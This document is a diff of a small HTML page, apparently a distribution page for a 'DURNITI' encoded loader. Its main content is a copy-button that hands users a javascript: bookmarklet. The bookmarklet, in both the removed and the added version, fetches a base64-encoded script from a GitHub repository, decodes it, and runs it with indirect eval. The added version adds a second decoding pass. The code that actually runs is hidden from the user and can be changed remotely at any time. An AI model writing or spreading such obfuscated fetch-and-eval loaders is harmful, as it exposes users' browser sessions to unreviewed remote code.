@@ -12,7 +12,7 @@ button{background:#1c6b45;border:1px solid #39d98a;color:#fff;border-radius:9px;
 <h1>DURNITI · ENCODED LOADER</h1>
 <div style="color:#7fae9b;font-size:12px">1 key · 1 device · encoded payload loaded at runtime</div>
 <p><button id="c">কপি করো</button></p>
-<pre id="t">javascript:(async()=>{const u='https://api.github.com/repos/tofazzalhacker3-cloud/Call-Of-Durnini/contents/durniti-panel.js?ref=main&t='+Date.now();let B='';try{const j=await(await fetch(u,{cache:'no-store'})).json();B=j.content.replace(/\s/g,'')}catch(e){}if(!B)B=(await(await fetch('https://raw.githubusercontent.com/tofazzalhacker3-cloud/Call-Of-Durnini/main/durniti-panel.js?v='+Date.now(),{cache:'no-store'})).text()).replace(/\s/g,'');const s=new TextDecoder().decode(Uint8Array.from(atob(B),c=>c.charCodeAt(0)));(0,eval)(s);})()</pre>
+<pre id="t">javascript:(async()=>{const d=x=>new TextDecoder().decode(Uint8Array.from(atob(x.replace(/\s/g,'')),c=>c.charCodeAt(0)));let s='';try{const j=await(await fetch('https://api.github.com/repos/tofazzalhacker3-cloud/Call-Of-Durnini/contents/durniti-panel.js?ref=main&t='+Date.now(),{cache:'no-store'})).json();s=d(j.content||'')}catch(e){}if(!s)s=(await(await fetch('https://raw.githubusercontent.com/tofazzalhacker3-cloud/Call-Of-Durnini/main/durniti-panel.js?v='+Date.now(),{cache:'no-store'})).text()).trim();try{const x=d(s);if(x&&x.indexOf('(function()')===0)s=x}catch(e){}if(s)(0,eval)(s);})()</pre>
 </div><script>
 document.getElementById('c').addEventListener('click',async()=>{const t=document.getElementById('t');try{await navigator.clipboard.writeText(t.textContent)}catch(e){}this.textContent='কপি হয়েছে ✓';setTimeout(()=>this.textContent='কপি করো',1600)});
 </script></body></html>
